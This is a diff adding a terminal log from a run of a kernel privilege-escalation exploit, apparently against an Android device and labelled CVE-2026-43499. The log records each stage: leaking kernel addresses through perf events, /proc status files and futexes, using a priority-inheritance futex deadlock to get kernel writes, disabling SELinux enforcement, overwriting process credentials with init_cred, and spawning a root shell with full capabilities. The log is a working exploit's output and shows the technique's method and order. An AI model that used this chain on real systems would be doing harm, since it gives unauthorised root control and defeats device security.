@@ -1,0 +1,64 @@
+[33m[*] [0mCVE-2026-43499 Exploit Engine Initiated
+[33m[*] [0mTarget PID: 26572 | UID: 2000 | GID: 2000
+[33m[*] [0mparent pre-exploit: u:r:shell:s0
+[33m[*] [0mperf_event_open CPU_CLOCK sampling 30000...
+[33m[*] [0mText base derived: 0xffffffe61f080000
+[33m[*] [0mLeaking selinux_state via /sys/fs/selinux/enforce...
+[33m[*] [0m  selinux round 1: votes=2
+[33m[*] [0m  selinux round 2: votes=4
+[33m[*] [0mSelinux state: 0xffffffe621879000 (votes: 4)
+[33m[*] [0mLeaking task_struct/cred via /proc/self/status
+[33m[*] [0m  task round 1: votes=41 cred_votes=9
+[32m[+] [0mTask ffffff9c72ffe480 | Cred ffffff9b03ff9900 (votes: 41)
+[33m[*] [0m[T+96ms] Memory layout resolved
+[33m[*] [0mtext_base=0xffffffe61f080000 slide=0x000000260f000000
+[33m[*] [0minit_task=0xffffffe621682540 selinux_st=0xffffffe621879000
+[33m[*] [0mwrite_val=0xffffffe621890000
+[33m[*] [0mThread Y spawned with TID 26573
+[33m[*] [0mLeaking task_struct/cred via /proc/self/task/26573/status
+[33m[*] [0m  task round 1: votes=77 cred_votes=11
+[32m[+] [0mTask ffffff9b45164300 | Cred ffffff9b03ff9900 (votes: 77)
+[33m[*] [0mLeaking syscall stack pointer via futex...
+[33m[*] [0m  waiter round 1: votes=111
+[33m[*] [0mWaiter stack pointer: 0xffffffc02e243a10 (votes: 111)
+[33m[*] [0mThread Y: locked pi2
+[33m[*] [0mThread X spawned
+[33m[*] [0mThread X: locked pi1
+[33m[*] [0mThread X: blocking on pi2 to form deadlock...
+[33m[*] [0mThread Y: waiting requeue on cond futex...
+[33m[*] [0mCMP_REQUEUE_PI result: -35 (expected -35)
+[33m[*] [0mtgkill(SIGUSR1) -> 0
+[33m[*] [0mThread Y: wait_requeue_pi returned -11
+[33m[*] [0mThread Y: stamping waiter into kernel stack...
+[33m[*] [0m[T+1261ms] Deadlock detected, waiter armed
+[33m[*] [0msettle: trigger_pi...
+[33m[*] [0msettle: trigger_pi ok
+[33m[*] [0m[T+1278ms] Waiter settled into zero-BSS
+[33m[*] [0mk_init_cred = 0xffffffe621691668
+[33m[*] [0mForking isolated root shell process...
+[33m[*] [0mLeaking task_struct/cred via /proc/self/status
+[33m[*] [0m  task round 1: votes=58 cred_votes=12
+[32m[+] [0mTask ffffff9bfcb6b240 | Cred ffffff9b24ff4480 (votes: 58)
+[33m[*] [0mChild PID: 26577 | Task: 0xffffff9bfcb6b240 | Cred: 0xffffff9b24ff4480
+[33m[*] [0mwrite_value: target=0xffffffe621879000 value=0xffffffe621890000 lock=0xffffffe621879a80, triggering PI
+[33m[*] [0mwrite_value: trigger_pi -> 0
+[32m[+] [0mSELinux write_trigger=1 enforce=1->0
+[32m[+] [0mSELinux permissive verified
+[33m[*] [0mwrite_value: target=0xffffff9bfcb6ba78 value=0xffffffe621691668 lock=0xffffffe621879b00, triggering PI
+[33m[*] [0mwrite_value: trigger_pi -> 0
+[32m[+] [0mChild task->cred -> init_cred
+[33m[*] [0mwrite_value: target=0xffffff9bfcb6ba80 value=0xffffffe621691668 lock=0xffffffe621879b80, triggering PI
+[33m[*] [0mwrite_value: trigger_pi -> 0
+[32m[+] [0mChild task->real_cred -> init_cred
+[33m[*] [0mwrite_value: target=0xffffffe62169166c value=0x0000000000000000 lock=0xffffffe621879c00, triggering PI
+[33m[*] [0mwrite_value: trigger_pi -> 0
+[32m[+] [0minit_cred uid/gid repaired to 0
+[33m[*] [0m[T+1437ms] Exploit complete, waking child shell
+[33m[*] [0m[T+1437ms] child woken
+[32m[+] [0m[CHILD] uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+[32m[+] [0m[CHILD] CapPrm:	0000003fffffffff
+[32m[+] [0m[CHILD] CapEff:	0000003fffffffff
+[32m[+] [0m[CHILD] CapBnd:	0000003fffffffff
+[33m[*] [0m[T+1494ms] id/caps printed
+[32m[+] [0m[CHILD] root shell (KernelSU NOT loaded). Type 'exit' to leave.
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
